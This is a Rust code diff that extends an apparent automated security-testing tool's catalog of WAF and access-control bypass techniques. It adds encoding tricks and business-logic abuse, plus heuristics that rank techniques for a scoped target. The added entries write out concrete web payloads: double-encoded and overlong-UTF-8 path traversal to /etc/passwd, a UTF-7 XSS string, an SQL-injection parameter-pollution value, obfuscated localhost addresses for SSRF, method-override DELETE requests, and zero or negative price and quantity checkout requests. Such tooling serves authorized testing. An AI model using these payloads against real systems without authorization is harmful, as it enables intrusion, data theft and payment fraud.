@@ -38,6 +38,13 @@ pub enum BypassFamily {
     SsrfRelay,
     /// Method/action override headers that slip past route-level ACLs.
     MethodOverride,
+    /// Encoding mechanisms that defeat WAF signature matching (double URL
+    /// encoding, Unicode overlong, charset tricks, HPP, IP obfuscation,
+    /// JSON shape bypasses).
+    AdvancedEncoding,
+    /// Business logic manipulation (price, quantity, coupon, workflow,
+    /// state-transition bypasses that are individually valid requests).
+    BusinessLogic,
 }
 
 impl BypassFamily {
@@ -51,6 +58,8 @@ impl BypassFamily {
             Self::JwtConfusion => "jwt_confusion",
             Self::SsrfRelay => "ssrf_relay",
             Self::MethodOverride => "method_override",
+            Self::AdvancedEncoding => "advanced_encoding",
+            Self::BusinessLogic => "business_logic",
         }
     }
 }
@@ -422,6 +431,261 @@ and pair each result with the benign baseline.",
         estimated_risk: 0.1,
         expected_information_gain: 0.75,
     },
+    // ===== Advanced Encoding — WAF signature defeat =====
+    BypassTechnique {
+        id: "double_url_encoding",
+        family: BypassFamily::AdvancedEncoding,
+        name: "Double URL encoding bypass",
+        description: "A WAF decodes once and blocks `../`, while the application decodes twice \
+        and serves the traversal. Send `%252e%252e%252f` (double-encoded `../`) so the WAF sees \
+        inert percent sequences while the backend resolves the traversal. Pair every probe with \
+        a benign single-encoded baseline.",
+        triggers: &[
+            "cloudflare",
+            "akamai",
+            "imperva",
+            "aws waf",
+            "modsecurity",
+            "iis",
+            "nginx",
+            "apache",
+            "tomcat",
+            "spring",
+            "dotnet",
+            "php",
+        ],
+        probe_hints: &[
+            "GET /%252e%252e%252fetc/passwd  (double-encoded ../)",
+            "Pair with /%2e%2e%2fetc/passwd (single-encoded) as the benign baseline",
+        ],
+        estimated_cost: 0.25,
+        estimated_risk: 0.1,
+        expected_information_gain: 0.8,
+    },
+    BypassTechnique {
+        id: "unicode_overlong_utf8",
+        family: BypassFamily::AdvancedEncoding,
+        name: "Unicode overlong UTF-8 bypass",
+        description: "IIS and legacy ASP.NET accept overlong UTF-8 sequences for path separators \
+        and dots (`%c0%af` = `/`, `%c1%1c` = `..`). A WAF matching ASCII `../` misses the overlong \
+        form, while the backend normalizes it into traversal.",
+        triggers: &["iis", "asp", "dotnet", "nginx", "apache", "tomcat", "php"],
+        probe_hints: &[
+            "GET /%c0%af%c0%afetc/passwd  (overlong /../)",
+            "GET /%c1%1c%c1%1cetc/passwd  (overlong ..)",
+        ],
+        estimated_cost: 0.3,
+        estimated_risk: 0.12,
+        expected_information_gain: 0.8,
+    },
+    BypassTechnique {
+        id: "charset_bypass",
+        family: BypassFamily::AdvancedEncoding,
+        name: "Charset-encoding bypass",
+        description: "Declaring a non-UTF-8 charset (e.g. UTF-7, ISO-8859-1, EUC-KR) can make \
+        the WAF's byte-level signature matcher miss reflected XSS or SQLi while the browser or \
+        application still decodes the payload. Use a charset the WAF does not normalize.",
+        triggers: &[
+            "cloudflare",
+            "akamai",
+            "imperva",
+            "modsecurity",
+            "apache",
+            "nginx",
+            "php",
+        ],
+        probe_hints: &[
+            "Content-Type: text/html; charset=utf-7  with +ADw-script+AD4-",
+            "Content-Type: text/html; charset=iso-8859-1  with high-byte payloads",
+        ],
+        estimated_cost: 0.2,
+        estimated_risk: 0.08,
+        expected_information_gain: 0.75,
+    },
+    BypassTechnique {
+        id: "http_parameter_pollution",
+        family: BypassFamily::AdvancedEncoding,
+        name: "HTTP parameter pollution (HPP)",
+        description: "Repeating the same parameter makes the WAF and the backend disagree about \
+        which value wins (first vs last vs concatenated). Inject the attack value as a duplicate \
+        parameter that the WAF ignores while the backend acts on it.",
+        triggers: &[
+            "asp", "dotnet", "iis", "php", "node", "express", "python", "flask", "django",
+        ],
+        probe_hints: &[
+            "?id=123&id=' OR 1=1--   (WAF sees the first, backend may use the last)",
+            "Compare behavior between single-param and double-param variants",
+        ],
+        estimated_cost: 0.15,
+        estimated_risk: 0.05,
+        expected_information_gain: 0.75,
+    },
+    BypassTechnique {
+        id: "ip_obfuscation",
+        family: BypassFamily::AdvancedEncoding,
+        name: "IP address obfuscation",
+        description: "IP allowlists and SSRF filters match dotted-decimal. Octal (`0177.0.0.1`), \
+        hex (`0x7f000001`), dword (`2130706433`), and bracketed IPv6 (`[::1]`) each reach localhost \
+        while string-match allowlists miss them.",
+        triggers: &[
+            "aws waf",
+            "cloudflare",
+            "nginx",
+            "apache",
+            "spring",
+            "dotnet",
+            "python",
+        ],
+        probe_hints: &[
+            "http://0177.0.0.1/  (octal localhost)",
+            "http://0x7f000001/   (hex localhost)",
+            "http://2130706433/   (dword localhost)",
+        ],
+        estimated_cost: 0.15,
+        estimated_risk: 0.08,
+        expected_information_gain: 0.7,
+    },
+    BypassTechnique {
+        id: "json_shape_bypass",
+        family: BypassFamily::AdvancedEncoding,
+        name: "JSON shape / type-confusion bypass",
+        description: "A WAF signature for `{\"admin\":true}` misses the same claim expressed as an \
+        array, a nested object, a quoted number, or a different key ordering. Send the payload \
+        in a shape the signature does not match while the backend still accepts it.",
+        triggers: &[
+            "aws waf",
+            "cloudflare",
+            "modsecurity",
+            "express",
+            "spring",
+            "dotnet",
+        ],
+        probe_hints: &[
+            "{\"admin\":\"true\"}  instead of {\"admin\":true}",
+            "{\"user\":{\"role\":\"admin\"}}  nested shape",
+            "[{\"admin\":true}]  array wrapper",
+        ],
+        estimated_cost: 0.2,
+        estimated_risk: 0.05,
+        expected_information_gain: 0.75,
+    },
+    BypassTechnique {
+        id: "method_override_variants",
+        family: BypassFamily::MethodOverride,
+        name: "Method override header variants",
+        description: "Beyond `X-HTTP-Method-Override`: `X-HTTP-Method`, `X-Method-Override`, \
+        `X-HTTP-Method-Override: DELETE` with a GET body, or `?_method=DELETE` in the query. \
+        The WAF enforces GET while the backend performs DELETE.",
+        triggers: &[
+            "express", "koa", "django", "rails", "laravel", "symfony", "spring", "dotnet", "asp",
+            "fastapi", "flask",
+        ],
+        probe_hints: &[
+            "GET /resource/42 with X-HTTP-Method-Override: DELETE",
+            "GET /resource/42?_method=DELETE",
+            "POST with X-HTTP-Method: PUT and the PUT body",
+        ],
+        estimated_cost: 0.2,
+        estimated_risk: 0.1,
+        expected_information_gain: 0.8,
+    },
+    // ===== Business Logic — individually valid, collectively invalid =====
+    BypassTechnique {
+        id: "price_manipulation",
+        family: BypassFamily::BusinessLogic,
+        name: "Client-supplied price manipulation",
+        description: "The checkout API accepts `price`, `total`, `amount`, or `discount` from the \
+        client. Setting price to 0, negative, or a fraction lets an order complete for less than \
+        the listed price — each request is individually valid.",
+        triggers: &[
+            "checkout", "cart", "payment", "price", "amount", "total", "discount",
+        ],
+        probe_hints: &[
+            "POST /checkout {\"price\":0,\"quantity\":1}",
+            "POST /checkout {\"price\":-1,\"quantity\":1}",
+            "POST /checkout {\"total\":0.01}",
+        ],
+        estimated_cost: 0.2,
+        estimated_risk: 0.05,
+        expected_information_gain: 0.9,
+    },
+    BypassTechnique {
+        id: "quantity_manipulation",
+        family: BypassFamily::BusinessLogic,
+        name: "Quantity manipulation",
+        description: "Negative, zero, fractional, or enormous quantities bypass inventory checks \
+        and pricing math. `-1` may credit the account instead of debiting; `0.0000001` may skip \
+        minimum-order validation.",
+        triggers: &["quantity", "qty", "count", "cart", "order", "inventory"],
+        probe_hints: &[
+            "{\"quantity\":-1}",
+            "{\"quantity\":0}",
+            "{\"quantity\":0.0000001}",
+            "{\"quantity\":999999999}",
+        ],
+        estimated_cost: 0.2,
+        estimated_risk: 0.05,
+        expected_information_gain: 0.85,
+    },
+    BypassTechnique {
+        id: "coupon_reuse",
+        family: BypassFamily::BusinessLogic,
+        name: "Coupon / promotion reuse",
+        description: "A single-use coupon is redeemed without server-side one-time enforcement. \
+        Replaying the same code across requests (or accounts) stacks discounts beyond the intended \
+        limit.",
+        triggers: &[
+            "coupon", "promo", "discount", "voucher", "referral", "credit",
+        ],
+        probe_hints: &[
+            "POST /redeem {\"code\":\"WELCOME50\"}  twice with the same session",
+            "Same code across two different owned accounts",
+        ],
+        estimated_cost: 0.2,
+        estimated_risk: 0.05,
+        expected_information_gain: 0.85,
+    },
+    BypassTechnique {
+        id: "workflow_skip",
+        family: BypassFamily::BusinessLogic,
+        name: "Workflow step skipping",
+        description: "Calling a later workflow step directly (payment before email verification, \
+        shipping before payment) bypasses server-side state-machine enforcement. Each step \
+        accepts the request in isolation.",
+        triggers: &[
+            "checkout",
+            "signup",
+            "onboarding",
+            "payment",
+            "verification",
+            "reset",
+        ],
+        probe_hints: &[
+            "POST /complete-payment without first hitting /verify-email",
+            "Call /finalize with a cart that was never paid",
+        ],
+        estimated_cost: 0.2,
+        estimated_risk: 0.05,
+        expected_information_gain: 0.8,
+    },
+    BypassTechnique {
+        id: "state_transition_bypass",
+        family: BypassFamily::BusinessLogic,
+        name: "State transition bypass",
+        description: "Issuing a transition the current state does not permit (refund an already \
+        refunded order, redeem an already spent credit, promote a guest user) because the server \
+        trusts the client-supplied state field instead of re-evaluating it server-side.",
+        triggers: &[
+            "refund", "status", "state", "role", "credit", "redeem", "promote",
+        ],
+        probe_hints: &[
+            "POST /refund {\"order_id\":X,\"state\":\"refunded\"}  twice",
+            "PATCH /user {\"role\":\"admin\"}  from a guest account",
+        ],
+        estimated_cost: 0.2,
+        estimated_risk: 0.08,
+        expected_information_gain: 0.85,
+    },
 ];
 
 /// Look a technique up by catalog id.
@@ -471,6 +735,17 @@ pub fn rank_for_scope(scope: &LiveScope) -> Vec<&'static BypassTechnique> {
                 *s += 1.0;
             }
         }
+        // A concrete WAF/CDN fingerprint is a stronger signal than a generic
+        // framework keyword match. Lift the two first probes this stack most
+        // directly informs so broad encoding signatures cannot displace them
+        // through alphabetical tie-breaking.
+        if matches!(
+            tech.category,
+            super::scope::TechCategory::Cdn | super::scope::TechCategory::Waf
+        ) {
+            bump(&mut scores, "spoof_url_rewrite", 2.0);
+            bump(&mut scores, "origin_parser_confusion", 2.0);
+        }
     }
 
     for endpoint in &scope.discovered_endpoints {
@@ -503,6 +778,54 @@ pub fn rank_for_scope(scope: &LiveScope) -> Vec<&'static BypassTechnique> {
             if lower.contains("http://") || lower.contains("https://") || lower.contains("url=") {
                 bump(&mut scores, "ssrf_redirect_relay", 1.0);
             }
+        }
+        // Price/quantity/discount/coupon/checkout fields are business-logic surfaces.
+        let body_words = endpoint
+            .request_body
+            .as_deref()
+            .map(|b| b.to_lowercase())
+            .unwrap_or_default();
+        let path_words = endpoint.path.to_lowercase();
+        let all_words = format!("{} {}", body_words, path_words);
+        let has_word = |needles: &[&str]| {
+            all_words
+                .split(|ch: char| !ch.is_ascii_alphanumeric())
+                .any(|word| needles.contains(&word))
+        };
+        if has_word(&["price", "amount", "total", "discount", "checkout", "cart"]) {
+            bump(&mut scores, "price_manipulation", 1.0);
+        }
+        if has_word(&["quantity", "qty", "count"]) {
+            bump(&mut scores, "quantity_manipulation", 1.0);
+        }
+        if has_word(&["coupon", "promo", "voucher", "referral"]) {
+            bump(&mut scores, "coupon_reuse", 1.0);
+        }
+        if has_word(&["workflow", "step", "onboarding", "verify"]) {
+            bump(&mut scores, "workflow_skip", 1.0);
+        }
+        if has_word(&["refund", "status", "state", "role", "credit", "redeem"]) {
+            bump(&mut scores, "state_transition_bypass", 1.0);
+        }
+        // Encoding-relevant shapes: reflected inputs, query params, JSON bodies.
+        if endpoint.parameters.iter().any(|parameter| {
+            matches!(
+                parameter.location,
+                super::scope::ParameterLocation::Query
+                    | super::scope::ParameterLocation::Body
+                    | super::scope::ParameterLocation::JsonBody
+                    | super::scope::ParameterLocation::MultipartFormData
+            )
+        }) {
+            bump(&mut scores, "http_parameter_pollution", 0.6);
+            bump(&mut scores, "charset_bypass", 0.5);
+            bump(&mut scores, "json_shape_bypass", 0.4);
+        }
+        if has_word(&["admin", "role", "user"]) {
+            bump(&mut scores, "json_shape_bypass", 0.4);
+        }
+        if has_word(&["localhost", "internal"]) || all_words.contains("127.0.0.1") {
+            bump(&mut scores, "ip_obfuscation", 0.8);
         }
     }
 
